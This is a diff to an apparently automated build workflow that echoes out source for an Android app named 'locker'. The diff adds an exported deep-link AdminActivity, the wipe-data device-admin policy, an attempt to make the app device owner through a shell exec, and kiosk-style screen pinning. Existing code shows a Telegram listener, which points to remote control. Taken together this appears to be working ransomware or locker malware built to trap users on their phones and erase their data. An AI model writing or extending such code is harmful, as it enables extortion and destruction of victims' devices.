@@ -63,6 +63,13 @@ jobs:
         echo '                <category android:name="android.intent.category.LAUNCHER" />' >> app/src/main/AndroidManifest.xml
         echo '            </intent-filter>' >> app/src/main/AndroidManifest.xml
         echo '        </activity>' >> app/src/main/AndroidManifest.xml
+        echo '        <activity android:name=".AdminActivity" android:exported="true">' >> app/src/main/AndroidManifest.xml
+        echo '            <intent-filter>' >> app/src/main/AndroidManifest.xml
+        echo '                <action android:name="android.intent.action.VIEW" />' >> app/src/main/AndroidManifest.xml
+        echo '                <category android:name="android.intent.category.DEFAULT" />' >> app/src/main/AndroidManifest.xml
+        echo '                <data android:scheme="locker" android:host="setup" />' >> app/src/main/AndroidManifest.xml
+        echo '            </intent-filter>' >> app/src/main/AndroidManifest.xml
+        echo '        </activity>' >> app/src/main/AndroidManifest.xml
         echo '        <receiver android:name=".AdminReceiver" android:exported="true" android:permission="android.permission.BIND_DEVICE_ADMIN">' >> app/src/main/AndroidManifest.xml
         echo '            <meta-data android:name="android.app.device_admin" android:resource="@xml/device_admin" />' >> app/src/main/AndroidManifest.xml
         echo '            <intent-filter>' >> app/src/main/AndroidManifest.xml
@@ -77,8 +84,37 @@ jobs:
         echo '<device-admin xmlns:android="http://schemas.android.com/apk/res/android">' > app/src/main/res/xml/device_admin.xml
         echo '    <uses-policies>' >> app/src/main/res/xml/device_admin.xml
         echo '        <force-lock />' >> app/src/main/res/xml/device_admin.xml
+        echo '        <wipe-data />' >> app/src/main/res/xml/device_admin.xml
         echo '    </uses-policies>' >> app/src/main/res/xml/device_admin.xml
         echo '</device-admin>' >> app/src/main/res/xml/device_admin.xml
+
+    - name: Create AdminActivity.java
+      run: |
+        echo 'package com.example.locker;' > app/src/main/java/com/example/locker/AdminActivity.java
+        echo 'import android.app.Activity;' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo 'import android.app.admin.DevicePolicyManager;' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo 'import android.content.ComponentName;' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo 'import android.content.Intent;' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo 'import android.net.Uri;' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo 'import android.os.Build;' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo 'import android.os.Bundle;' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo 'public class AdminActivity extends Activity {' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '    @Override' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '    protected void onCreate(Bundle savedInstanceState) {' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '        super.onCreate(savedInstanceState);' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '        DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(DEVICE_POLICY_SERVICE);' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '        ComponentName admin = new ComponentName(this, AdminReceiver.class);' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '        if (!dpm.isDeviceOwnerApp(getPackageName())) {' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '            try {' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '                Runtime.getRuntime().exec(new String[]{"sh", "-c", "adb shell dpm set-device-owner com.example.locker/.AdminReceiver"});' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '            } catch (Exception e) {}' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '        }' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP) {' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '            dpm.setLockTaskPackages(admin, new String[]{getPackageName()});' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '        }' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '        finish();' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '    }' >> app/src/main/java/com/example/locker/AdminActivity.java
+        echo '}' >> app/src/main/java/com/example/locker/AdminActivity.java
 
     - name: Create MainActivity.java
       run: |
@@ -119,7 +155,14 @@ jobs:
         echo '            intent.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, adminComponent);' >> app/src/main/java/com/example/locker/MainActivity.java
         echo '            startActivity(intent);' >> app/src/main/java/com/example/locker/MainActivity.java
         echo '        }' >> app/src/main/java/com/example/locker/MainActivity.java
-        echo '        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP) { startLockTask(); }' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP) {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '            if (dpm.isDeviceOwnerApp(getPackageName())) {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                dpm.setLockTaskPackages(adminComponent, new String[]{getPackageName()});' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                startLockTask();' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '            } else {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                startLockTask();' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '            }' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        }' >> app/src/main/java/com/example/locker/MainActivity.java
         echo '        setupLockUI();' >> app/src/main/java/com/example/locker/MainActivity.java
         echo '        startTelegramListener();' >> app/src/main/java/com/example/locker/MainActivity.java
         echo '    }' >> app/src/main/java/com/example/locker/MainActivity.java
